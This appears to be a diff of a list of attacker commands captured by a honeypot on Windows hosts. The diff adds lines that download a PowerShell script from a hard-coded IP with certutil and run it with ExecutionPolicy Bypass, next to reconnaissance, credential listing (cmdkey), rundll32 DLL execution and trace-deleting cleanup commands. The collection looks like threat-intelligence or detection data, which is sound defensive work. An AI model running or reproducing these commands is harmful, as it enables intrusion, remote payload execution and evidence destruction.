@@ -94,6 +94,7 @@ hostname
 (netsh http show sslcert) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (netstat -ano) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (nslookup myip.opendns.com resolver1.opendns.com) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
+(powershell -NoP -ExecutionPolicy Bypass -File C:\ProgramData\r.ps1) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (route print) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (schtasks /query /fo LIST /v) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (systeminfo) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
@@ -123,6 +124,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (%windir%\system32\inetsrv\appcmd.exe list site && %windir%\system32\inetsrv\appcmd.exe list vdir) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -NoProfile -Command "ls C:\Windows\Temp\GnKXWU.dll") > %TEMP%\o 2> %TEMP%\e & echo GWYGDVQD>>%TEMP%\o
 (C:\Windows\System32\rundll32.exe C:\Windows\Temp\GnKXWU.dll,DlgProcessExW) > %TEMP%\o 2> %TEMP%\e & echo GWYGDVQD>>%TEMP%\o
+(certutil -urlcache -split -f http://103.235.75.153:18080/r.ps1 C:\ProgramData\r.ps1) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\026 2> %TEMP%\026e & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\07t 2> %TEMP%\07te & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\0do 2> %TEMP%\0doe & echo NEMESIIS-END>>%TEMP%\o
@@ -2129,7 +2131,6 @@ powershell -NoProfile -Command echo NMSgjqza
 (hostname&whoami) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (hostname) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (powershell -NoP -Command "try{iwr -UseBasicParsing http://103.235.75.153:18080/r.ps1 -OutFile C:\ProgramData\r.ps1; (Get-Item C:\ProgramData\r.ps1).Length}catch{$_.Exception.Message}") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
-(powershell -NoP -ExecutionPolicy Bypass -File C:\ProgramData\r.ps1) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (powershell.exe ls C:\Windows\Temp\GnKXWU.dll) > %TEMP%\o 2> %TEMP%\e & echo GWYGDVQD>>%TEMP%\o
 (rundll32.exe C:\Windows\Temp\GnKXWU.dll,DlgProcessExW) > %TEMP%\o 2> %TEMP%\e & echo GWYGDVQD>>%TEMP%\o
 (start "" /b cmd /c "ping -n 3 <honeypot> >nul & del /f /q %TEMP%\o %TEMP%\e >nul 2>&1 & del /f /q %windir%\temp\o %windir%\temp\e >nul 2>&1 & rd /s /q c:\windows\temp\DiagOutputDir >nul 2>&1") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
